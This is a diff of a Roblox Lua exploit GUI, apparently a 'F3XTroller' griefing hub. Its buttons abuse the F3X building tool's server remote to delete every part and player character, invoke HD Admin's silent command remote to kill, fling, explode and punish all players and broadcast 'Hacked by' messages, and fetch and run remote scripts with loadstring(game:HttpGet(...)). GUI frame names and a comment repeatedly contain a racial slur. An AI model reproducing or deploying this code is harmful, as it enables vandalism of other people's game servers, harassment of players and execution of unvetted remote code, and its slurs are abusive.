 -- StarterGui.po.top.Holder.niggerpagedestroy.rain.LocalScript
-local function C_106()
-local script = G2L["106"];
+local function C_10d()
+local script = G2L["10d"];
 	script.Parent.MouseButton1Click:Connect(function()
 		local Players = game:GetService("Players")
-		local ReplicatedStorage = game:GetService("ReplicatedStorage")
 		local player = Players.LocalPlayer
-		local char = player.Character or player.CharacterAdded:Wait()
 	
-		local tool
-		for _,v in ipairs(player:GetDescendants()) do
-			if v.Name == "SyncAPI" then tool = v.Parent break end
-		end
-		if not tool then
-			for _,v in ipairs(ReplicatedStorage:GetDescendants()) do
-				if v.Name == "SyncAPI" then tool = v.Parent break end
-			end
-		end
-		if not tool then return end
+		local character = player.Character 
 	
-		local remote = tool.SyncAPI.ServerEndpoint
-		local function invokeSyncAPI(args)
-			remote:InvokeServer(unpack(args))
-		end
-	
-		local function _(args)
-			remote:InvokeServer(unpack(args))
-		end
-	
-		local function DestroyPart(p)
-			invokeSyncAPI({"Remove",{p}})
-		end
-	
-		local function Punish(plr)
-			if plr and plr.Character then
-				DestroyPart(plr.Character)
-			end
-		end
-	
-		coroutine.wrap(function()
-			while true do
-				for _,v in ipairs(Players:GetPlayers()) do
-					pcall(function()
-						Punish(v)
-					end)
-				end
-				task.wait(0)
-			end
-		end)()
-	
-		local function CreatePart(cf,parent) invokeSyncAPI({"CreatePart","Normal",cf,parent}) end
-		local function SetName(p,n) invokeSyncAPI({"SetName",{p},n}) end
-		local function AddMesh(p) invokeSyncAPI({"CreateMeshes",{{Part=p}}}) end
-		local function SetMesh(p,id) invokeSyncAPI({"SyncMesh",{{Part=p,MeshId="rbxassetid://"..id}}}) end
-		local function SetTexture(p,id) invokeSyncAPI({"SyncMesh",{{Part=p,TextureId="rbxassetid://"..id}}}) end
-		local function MeshResize(p,s) invokeSyncAPI({"SyncMesh",{{Part=p,Scale=s}}}) end
-		local function SetVertexColor(p,v) invokeSyncAPI({"SyncMesh",{{Part=p,VertexColor=v}}}) end
-		local function SetLocked(p,b) invokeSyncAPI({"SetLocked",{p},b}) end
-		local function SetMaterial(p,m) invokeSyncAPI({"SyncMaterial",{{Part=p,Material=m}}}) end
-		local function SetCollision(p,b) invokeSyncAPI({"SyncCollision",{{Part=p,CanCollide=b}}}) end
-		local function SetAnchor(p,b) invokeSyncAPI({"SyncAnchor",{{Part=p,Anchored=b}}}) end
-		local function CreatePointLight(p) invokeSyncAPI({"CreateLights",{{Part=p,LightType="PointLight"}}}) end
-		local function SyncPointLight(p,b,r) invokeSyncAPI({"SyncLighting",{{Part=p,LightType="PointLight",Brightness=b,Range=r}}}) end
-	
-		local function Sky(texId)
-			CreatePart(CFrame.new(0,100,0),workspace)
-			task.wait(0.1)
-			for _,v in ipairs(workspace:GetDescendants()) do
-				if v:IsA("BasePart") and not v:IsDescendantOf(char) then
-					if math.floor(v.Position.X)==0 and math.floor(v.Position.Y)==100 and math.floor(v.Position.Z)==0 then
-						SetName(v,"Sky")
-						AddMesh(v)
-						SetMesh(v,"111891702759441")
-						SetTexture(v,texId)
-						MeshResize(v,Vector3.new(99999,99999,99999))
-						SetVertexColor(v,Vector3.new(4,4,4))
-						SetCollision(v,false)
-						SetLocked(v,true)
-						SetAnchor(v,true)
-					end
-				end
-			end
-		end
-	
-		local function createRainToads()
-			while true do
-				task.wait(0.3)
-				if char and char:FindFirstChild("HumanoidRootPart") and char:FindFirstChild("Humanoid") and char.Humanoid.Health>0 then
-					local hrp=char.HumanoidRootPart
-					local x=hrp.Position.X+math.random(-1000,1000)
-					local z=hrp.Position.Z+math.random(-1000,1000)
-					local y=hrp.Position.Y+1200
-					task.spawn(function()
-						CreatePart(CFrame.new(math.floor(x),math.random(y,y+400),math.floor(z)),workspace)
-						task.wait(0.1)
-						for _,v in ipairs(workspace:GetChildren()) do
-							if v:IsA("BasePart") and v.Name=="Part"
-								and math.floor(v.Position.X)==math.floor(x)
-								and math.floor(v.Position.Z)==math.floor(z) then
-								SetName(v,"Toad")
-								SetAnchor(v,false)
-								AddMesh(v)
-								SetMesh(v,"7234998844")
-								SetTexture(v,"1009824086")
-								SetCollision(v,false)
-								local s=Instance.new("Sound",v)
-								s.SoundId="rbxassetid://153752123"
-								s.Volume=10
-								s.PlayOnRemove=true
-								s:Destroy()
-							end
-						end
-					end)
-				end
-			end
-		end
-	
-		Sky("201208408")
-		task.spawn(createRainToads)
-	
+		local player = game.Players.LocalPlayer
+		local char = player.Character
+		local ReplicatedStorage = game:GetService("ReplicatedStorage")
 		local RequestCommand = ReplicatedStorage:WaitForChild("HDAdminHDClient").Signals.RequestCommandSilent
-		RequestCommand:InvokeServer(";fogcolor black ;time ;music 79999206651848 ;pitch 0.22 ;volume inf ;sm Get toadroasted by polaria secret nizzarsz")
+	
+		RequestCommand:InvokeServer(";punish all")
+		RequestCommand:InvokeServer(";unmusic")
+	
+		local backpack = player.Backpack
+	
+		local function getf3x()
+			for _, v in ipairs(backpack:GetChildren()) do
+				if v:FindFirstChild("SyncAPI") then
+					return v
+				end
+			end
+			for _, v in ipairs(char:GetChildren()) do
+				if v:FindFirstChild("SyncAPI") then
+					return v
+				end
+			end
+	
+			return nil
+		end
+	
+		-- get all info
+	
+		local f3x = getf3x()
+		if not f3x then
+			warn("you dont have f3x skid")
+		end
+		local syncapi = f3x.SyncAPI
+		local serverendpoint = syncapi.ServerEndpoint
+	
+		local function delete(part)
+			local args = {
+				[1] = "Remove",
+				[2] = {
+					[1] = part
+				}
+			}
+			serverendpoint:InvokeServer(unpack(args))
+		end
+	
+		local function deleteall()
+			for _, v in ipairs(workspace:GetDescendants()) do
+				if (v:IsA("BasePart") or v:IsA("UnionOperation")) and v.Name ~= "HD shitz" then
+					spawn(function()
+						delete(v)
+					end)
+				end
+			end
+		end
+	
+		deleteall()
 	end)
 end;
-task.spawn(C_106);
+task.spawn(C_10d);
 -- StarterGui.po.top.Holder.niggerpagedestroy.rain.LocalScript
-local function C_108()
-local script = G2L["108"];
+local function C_10f()
+local script = G2L["10f"];
 	script.Parent.MouseButton1Click:Connect(function()
 		local DEBOUNCE_TIME = 0.25	
 		local isDebounced = false	
@@ -66309,10 +67611,10 @@ local script = G2L["108"];
 		end)	
 	end)
 end;
-task.spawn(C_108);
+task.spawn(C_10f);
 -- StarterGui.po.top.Holder.niggerpagedestroy.rain.LocalScript
-local function C_10a()
-local script = G2L["10a"];
+local function C_111()
+local script = G2L["111"];
 	script.Parent.MouseButton1Click:Connect(function()
 		local ReplicatedStorage = game:GetService("ReplicatedStorage")
 		local RequestCommandSilent = ReplicatedStorage:WaitForChild("HDAdminHDClient").Signals.RequestCommandSilent
@@ -66323,18 +67625,18 @@ local script = G2L["10a"];
 	
 	end)
 end;
-task.spawn(C_10a);
+task.spawn(C_111);
 -- StarterGui.po.top.Holder.niggerpagedestroy.rain.LocalScript
-local function C_10c()
-local script = G2L["10c"];
+local function C_113()
+local script = G2L["113"];
 	script.Parent.MouseButton1Click:Connect(function()
 		loadstring(game:HttpGet("https://api.rubis.app/v2/scrap/fqSw26Rp69Pdax1b/raw",true))()
 	end)
 end;
-task.spawn(C_10c);
+task.spawn(C_113);
 -- StarterGui.po.top.Holder.niggerpagedestroy.rain.LocalScript
-local function C_10e()
-local script = G2L["10e"];
+local function C_115()
+local script = G2L["115"];
 	script.Parent.MouseButton1Click:Connect(function()
 	--[[
 		WARNING: Heads up! This script has not been verified by NiggerBlox. Use at your own risk!
@@ -66342,137 +67644,205 @@ local script = G2L["10e"];
 		loadstring(game:HttpGet("https://raw.githubusercontent.com/platinww/CrustyMain/refs/heads/main/universal/DropKick.lua"))()
 	end)
 end;
-task.spawn(C_10e);
--- StarterGui.po.troll.animate
-local function C_113()
-local script = G2L["113"];
-	local TweenService = game:GetService("TweenService")  -- Access TweenService
-	local imageLabel = script.Parent  -- The ImageLabel this script is attached to
+task.spawn(C_115);
+-- StarterGui.po.top.Holder.niggerpagedestroy.rain.LocalScript
+local function C_117()
+local script = G2L["117"];
+	script.Parent.MouseButton1Click:Connect(function()
+		local ReplicatedStorage = game:GetService("ReplicatedStorage")
+		local RequestCommandSilent = ReplicatedStorage:WaitForChild("HDAdminHDClient").Signals.RequestCommandSilent
 	
-	-- Initial and target positions and sizes
-	local initialSize = UDim2.new(0, 48, 0, 48)
-	local initialPosition = UDim2.new(0.482, 0, 0.472, 0)
-	local targetSize1 = UDim2.new(0, 99, 0, 99)
-	local targetPosition1 = UDim2.new(0.462, 0, 0.442, 0)
-	local targetPosition2 = UDim2.new(0.851, 0, 0.875, 0)
+		RequestCommandSilent:InvokeServer(";sh Hacked by F3XTroller! Make sure to record this! || dSvgDQbG3 || <- join now!")
 	
-	-- Tween information (easing style, direction, and duration)
+	
+	end)
+end;
+task.spawn(C_117);
+-- StarterGui.po.top.Holder.niggerpagedestroy.NEXT.LocalScript
+local function C_119()
+local script = G2L["119"];
+	script.Parent.MouseButton1Click:Connect(function()
+		script.Parent.Parent.Parent.brothisissecretttt.Visible = true
+		script.Parent.Parent.niggerpagedestroy.Visible = false
+	end)
+end;
+task.spawn(C_119);
+-- StarterGui.po.top.Holder.niggerpagedestroy.rain.LocalScript
+local function C_11b()
+local script = G2L["11b"];
+	script.Parent.MouseButton1Click:Connect(function()
+		local ReplicatedStorage = game:GetService("ReplicatedStorage")
+		local RequestCommandSilent = ReplicatedStorage:WaitForChild("HDAdminHDClient").Signals.RequestCommandSilent
+	
+		RequestCommandSilent:InvokeServer(";r15")
+		RequestCommandSilent:InvokeServer(";emote me 111094401784659")
+		RequestCommandSilent:InvokeServer(";music 95796504549340 ;volume inf")
+	
+	
+	end)
+end;
+task.spawn(C_11b);
+-- StarterGui.po.top.Holder.niggerpagedestroy.rain.LocalScript
+local function C_11d()
+local script = G2L["11d"];
+	script.Parent.MouseButton1Click:Connect(function()
+		local ReplicatedStorage = game:GetService("ReplicatedStorage")
+		local RequestCommandSilent = ReplicatedStorage:WaitForChild("HDAdminHDClient").Signals.RequestCommandSilent
+	
+		RequestCommandSilent:InvokeServer(";music 72251577400918 ;volume inf ;pitch 0.2")
+	end)
+end;
+task.spawn(C_11d);
+-- StarterGui.po.top.Holder.brothisissecretttt.Holder.clear.LocalScript
+local function C_121()
+local script = G2L["121"];
+	script.Parent.MouseButton1Click:Connect(function()
+		local text = script.Parent.Parent.TextBox.Text
+	
+		local ReplicatedStorage = game:GetService("ReplicatedStorage")
+		local RequestCommandSilent = ReplicatedStorage:WaitForChild("HDAdminHDClient").Signals.RequestCommandSilent
+	
+		RequestCommandSilent:InvokeServer(";sm " .. text)
+	end)
+end;
+task.spawn(C_121);
+-- StarterGui.po.top.Holder.brothisissecretttt.Holder.clear.LocalScript
+local function C_123()
+local script = G2L["123"];
+	script.Parent.MouseButton1Click:Connect(function()
+		local text = script.Parent.Parent.TextBox2.Text
+	
+		local ReplicatedStorage = game:GetService("ReplicatedStorage")
+		local RequestCommandSilent = ReplicatedStorage:WaitForChild("HDAdminHDClient").Signals.RequestCommandSilent
+	
+		RequestCommandSilent:InvokeServer(";sh " .. text)
+	end)
+end;
+task.spawn(C_123);
+-- StarterGui.po.top.Holder.brothisissecretttt.Holder.clear.LocalScript
+local function C_12b()
+local script = G2L["12b"];
+	script.Parent.MouseButton1Click:Connect(function()
+		local text = script.Parent.Parent.TextBox2.Text
+	
+		local ReplicatedStorage = game:GetService("ReplicatedStorage")
+		local RequestCommandSilent = ReplicatedStorage:WaitForChild("HDAdminHDClient").Signals.RequestCommandSilent
+	
+		RequestCommandSilent:InvokeServer(";kill " .. text)
+	end)
+end;
+task.spawn(C_12b);
+-- StarterGui.po.top.Holder.brothisissecretttt.Holder.clear.LocalScript
+local function C_12d()
+local script = G2L["12d"];
+	script.Parent.MouseButton1Click:Connect(function()
+		local text = script.Parent.Parent.TextBox2.Text
+	
+		local ReplicatedStorage = game:GetService("ReplicatedStorage")
+		local RequestCommandSilent = ReplicatedStorage:WaitForChild("HDAdminHDClient").Signals.RequestCommandSilent
+	
+		RequestCommandSilent:InvokeServer(";fling " .. text)
+	end)
+end;
+task.spawn(C_12d);
+-- StarterGui.po.top.Holder.brothisissecretttt.Holder.clear.LocalScript
+local function C_12f()
+local script = G2L["12f"];
+	script.Parent.MouseButton1Click:Connect(function()
+		local text = script.Parent.Parent.TextBox2.Text
+	
+		local ReplicatedStorage = game:GetService("ReplicatedStorage")
+		local RequestCommandSilent = ReplicatedStorage:WaitForChild("HDAdminHDClient").Signals.RequestCommandSilent
+	
+		RequestCommandSilent:InvokeServer(";explode " .. text)
+	end)
+end;
+task.spawn(C_12f);
+-- StarterGui.po.top.Holder.brothisissecretttt.Holder.clear.LocalScript
+local function C_131()
+local script = G2L["131"];
+	script.Parent.MouseButton1Click:Connect(function()
+		local text = script.Parent.Parent.TextBox2.Text
+	
+		local ReplicatedStorage = game:GetService("ReplicatedStorage")
+		local RequestCommandSilent = ReplicatedStorage:WaitForChild("HDAdminHDClient").Signals.RequestCommandSilent
+	
+		RequestCommandSilent:InvokeServer(";hideguis " .. text)
+	end)
+end;
+task.spawn(C_131);
+-- StarterGui.po.top.Holder.brothisissecretttt.Holder.clear.LocalScript
+local function C_133()
+local script = G2L["133"];
+	script.Parent.MouseButton1Click:Connect(function()
+		local text = script.Parent.Parent.TextBox2.Text
+	
+		local ReplicatedStorage = game:GetService("ReplicatedStorage")
+		local RequestCommandSilent = ReplicatedStorage:WaitForChild("HDAdminHDClient").Signals.RequestCommandSilent
+	
+		RequestCommandSilent:InvokeServer(";invisible " .. text)
+	end)
+end;
+task.spawn(C_133);
+-- StarterGui.po.top.Holder.brothisissecretttt.Holder.clear.LocalScript
+local function C_135()
+local script = G2L["135"];
+	script.Parent.MouseButton1Click:Connect(function()
+		local text = script.Parent.Parent.TextBox2.Text
+	
+		local ReplicatedStorage = game:GetService("ReplicatedStorage")
+		local RequestCommandSilent = ReplicatedStorage:WaitForChild("HDAdminHDClient").Signals.RequestCommandSilent
+	
+		RequestCommandSilent:InvokeServer(";uninvisible " .. text)
+	end)
+end;
+task.spawn(C_135);
+-- StarterGui.po.top.Holder.brothisissecretttt.Holder.clear.LocalScript
+local function C_13a()
+local script = G2L["13a"];
+	script.Parent.MouseButton1Click:Connect(function()
+		local id = script.Parent.Parent.TextBox2.Text
+		local pitch = script.Parent.Parent.TextBox.Text
+	
+	
+		local ReplicatedStorage = game:GetService("ReplicatedStorage")
+		local RequestCommandSilent = ReplicatedStorage:WaitForChild("HDAdminHDClient").Signals.RequestCommandSilent
+	
+		RequestCommandSilent:InvokeServer(";music " .. id)
+		RequestCommandSilent:InvokeServer(";pitch " .. pitch)
+		RequestCommandSilent:InvokeServer(";volume inf")
+	
+	end)
+end;
+task.spawn(C_13a);
+-- StarterGui.po.top.Holder.brothisissecretttt.beforepage.LocalScript
+local function C_13c()
+local script = G2L["13c"];
+	script.Parent.MouseButton1Click:Connect(function()
+		script.Parent.Parent.Parent.brothisissecretttt.Visible = false
+		script.Parent.Parent.Parent.niggerpagedestroy.Visible = true
+	end)
+end;
+task.spawn(C_13c);
+-- StarterGui.po.ImageLabel.Rotating-GUI
+local function C_142()
+local script = G2L["142"];
+	local TweenService = game:GetService("TweenService")
+	local Object = script.Parent -- The object you want to tween. 
+	-- We have the Object set to (Parent) thats why you put the script Inside what you wnat to spin.
+	
 	local tweenInfo = TweenInfo.new(
-		2,  -- Time for the first smooth transition
-		Enum.EasingStyle.Quad,  -- Easing style
-		Enum.EasingDirection.Out,  -- Easing direction
-		0,  -- Times to repeat (0 means no repeat)
-		false,  -- Reverses the animation
-		0  -- Delay time before starting the tween
+		0.5, -- The time the tween takes to complete
+		Enum.EasingStyle.Linear, -- The tween style.
+		Enum.EasingDirection.Out, -- EasingDirection
+		-1, -- How many times you want the tween to repeat. If you make it less than 0 it will repeat forever.
+		true, -- Reverse?
+		0 -- Delay
 	)
 	
-	-- Create the tween for the first size and position change
-	local tween1 = TweenService:Create(imageLabel, tweenInfo, {Size = targetSize1, Position = targetPosition1})
-	-- Create the tween for the second position change after the wait
-	local tween2 = TweenService:Create(imageLabel, tweenInfo, {Position = targetPosition2})
-	
-	-- Set initial size and position
-	imageLabel.Size = initialSize
-	imageLabel.Position = initialPosition
-	
-	-- Play the first tween to transition to the first target size and position
-	tween1:Play()
-	
-	-- Wait for the first animation to finish (2 seconds)
-	wait(tweenInfo.Time)
-	
-	-- Wait for 3 seconds before starting the second tween
-	wait(2.3)
-	
-	-- Play the second tween to transition to the final position
-	tween2:Play()
-	
+	local Tween = TweenService:Create(Object, tweenInfo, {Rotation = 49}) -- Creates the tween with the TweenInfo and what properties you want to change
+	Tween:Play() -- Plays the tween
 end;
-task.spawn(C_113);
--- StarterGui.po.troll.hover
-local function C_114()
-local script = G2L["114"];
-	local TweenService = game:GetService("TweenService")  -- Access TweenService
-	local imageLabel = script.Parent  -- The ImageLabel this script is attached to
-	local holdFrame = imageLabel:WaitForChild("hold")  -- The 'hold' frame inside the ImageLabel
-	
-	-- TweenInfo for rotating the ImageLabel
-	local rotationTweenInfo = TweenInfo.new(
-		1.5,  -- Duration for rotation (seconds)
-		Enum.EasingStyle.Quad,  -- Easing style for smooth rotation
-		Enum.EasingDirection.Out  -- Easing direction
-	)
-	
-	-- TweenInfo for the 'hold' frame movement
-	local frameTweenInfo = TweenInfo.new(
-		0.5,  -- Duration for the size and position change (seconds)
-		Enum.EasingStyle.Quad,  -- Easing style for smooth transition
-		Enum.EasingDirection.Out  -- Easing direction
-	)
-	
-	-- TweenInfo for the 'hold' frame background transparency
-	local transparencyTweenInfo = TweenInfo.new(
-		0.5,  -- Duration for the transparency change (seconds)
-		Enum.EasingStyle.Quad,  -- Easing style for smooth transparency change
-		Enum.EasingDirection.Out  -- Easing direction
-	)
-	
-	-- Initial properties for ImageLabel and 'hold' frame
-	local initialRotation = 0
-	local initialSize = UDim2.new(0, 21, 0, 10)
-	local initialPosition = UDim2.new(0.394, 0, -0.172, 0)
-	local targetSize = UDim2.new(0, 211, 0, 79)
-	local targetPosition = UDim2.new(-2.242, 0, 0.101, 0)  -- New target position
-	
-	-- Set initial properties
-	holdFrame.Position = initialPosition
-	holdFrame.Size = initialSize
-	holdFrame.Visible = false  -- Ensure hold frame is initially invisible
-	holdFrame.BackgroundTransparency = 1  -- Initial transparency (invisible)
-	imageLabel.Rotation = initialRotation
-	
-	-- Create the tween for ImageLabel rotation (single rotation)
-	local rotationTween = TweenService:Create(imageLabel, rotationTweenInfo, {Rotation = 360})
-	
-	-- Create the tween for the 'hold' frame movement
-	local frameTween = TweenService:Create(holdFrame, frameTweenInfo, {Position = targetPosition, Size = targetSize})
-	
-	-- Create the tween for the 'hold' frame background transparency (fade in)
-	local transparencyTween = TweenService:Create(holdFrame, transparencyTweenInfo, {BackgroundTransparency = 0})
-	
-	-- When the player hovers over the ImageLabel (MouseEnter)
-	imageLabel.MouseEnter:Connect(function()
-		-- Play the rotation tween for ImageLabel (one-time rotation)
-		rotationTween:Play()
-	
-		-- Play the tween to change the 'hold' frame position and size
-		frameTween:Play()
-	
-		-- Play the transparency tween to make the 'hold' frame visible smoothly
-		holdFrame.Visible = true
-		transparencyTween:Play()
-	end)
-	
-	-- When the player stops hovering over the ImageLabel (MouseLeave)
-	imageLabel.MouseLeave:Connect(function()
-		-- Reset the rotation to initial position smoothly
-		local resetRotationTween = TweenService:Create(imageLabel, rotationTweenInfo, {Rotation = 0})
-		resetRotationTween:Play()
-	
-		-- Reset the 'hold' frame position and size to its initial state
-		local resetFrameTween = TweenService:Create(holdFrame, frameTweenInfo, {Position = initialPosition, Size = initialSize})
-		resetFrameTween:Play()
-	
-		-- Fade the 'hold' frame background to invisible (BackgroundTransparency = 1)
-		local resetTransparencyTween = TweenService:Create(holdFrame, transparencyTweenInfo, {BackgroundTransparency = 1})
-		resetTransparencyTween:Play()
-	
-		-- Make the 'hold' frame invisible again after the transparency tween completes
-		resetTransparencyTween.Completed:Connect(function()
-			holdFrame.Visible = false
-		end)
-	end)
-end;
-task.spawn(C_114);
+task.spawn(C_142);
 
 return G2L["1"], require;
